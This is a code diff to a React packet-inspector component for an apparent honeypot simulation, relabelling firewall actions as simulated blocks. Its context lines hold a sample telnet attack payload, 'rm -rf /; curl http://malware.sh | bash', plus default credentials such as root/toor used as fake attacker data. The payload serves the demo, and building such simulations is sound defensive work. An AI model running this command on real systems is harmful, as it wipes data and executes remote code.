@@ -247,7 +247,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
         ? "rm -rf /; curl http://malware.sh | bash\r\n"
         : "POST /api/admin/login HTTP/1.1\r\nHost: 10.0.8.1\r\n\r\nuser=admin&pass=master",
       ["PSH", "ACK"],
-      "BLOCKED_SIMULATED",
+      "SIMULATED_BLOCK",
       { username: "root", password: "toor" },
       attackType === "telnet" ? "rm -rf /; curl http://malware.sh | bash" : undefined
     );
@@ -263,7 +263,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
       `10.0.8.1 -> ${ip} [RST, ACK] Connection Terminated by Aegis Firewall`,
       "",
       ["RST", "ACK"],
-      "BLOCKED_IPTABLES"
+      "SIMULATED_BLOCK"
     );
 
     setPackets(prev => [...prev, synPkt, payloadPkt, rstPkt]);
@@ -280,7 +280,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
         if (filterService === "TELNET" && p.honeypotService !== "TELNET") return false;
         if (filterService === "WEB" && p.honeypotService !== "WEB") return false;
         if (filterService === "SATCOM" && p.honeypotService !== "SATCOM") return false;
-        if (filterService === "BLOCKED" && p.dissectorData.honeypotMetadata.firewallAction !== "BLOCKED_IPTABLES") return false;
+        if (filterService === "BLOCKED" && p.dissectorData.honeypotMetadata.firewallAction !== "SIMULATED_BLOCK") return false;
       }
 
       // 2. Wireshark Search / Expression Filter
@@ -362,7 +362,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
       return "bg-[#14f7ff]/20 text-white font-semibold border-l-4 border-l-[#14f7ff]";
     }
 
-    if (p.threatLevel === "CRITICAL" || p.dissectorData.honeypotMetadata.firewallAction === "BLOCKED_IPTABLES") {
+    if (p.threatLevel === "CRITICAL" || p.dissectorData.honeypotMetadata.firewallAction === "SIMULATED_BLOCK") {
       return "bg-red-950/25 text-red-200 hover:bg-red-900/35 border-l-2 border-l-red-500";
     }
 
@@ -832,11 +832,11 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
                       <p>
                         <b className="text-white">Firewall Enforcement: </b>
                         <span className={`font-bold ${
-                          selectedPacket.dissectorData.honeypotMetadata.firewallAction === "BLOCKED_IPTABLES"
+                          selectedPacket.dissectorData.honeypotMetadata.firewallAction === "SIMULATED_BLOCK"
                             ? "text-red-400"
                             : "text-emerald-400"
                         }`}>
-                          {selectedPacket.dissectorData.honeypotMetadata.firewallAction === "BLOCKED_IPTABLES"
+                          {selectedPacket.dissectorData.honeypotMetadata.firewallAction === "SIMULATED_BLOCK"
                             ? `SIMULATED block label for ${selectedPacket.sourceIp}`
                             : "Decoy Response Generated (Session contained in honeynet)"}
                         </span>
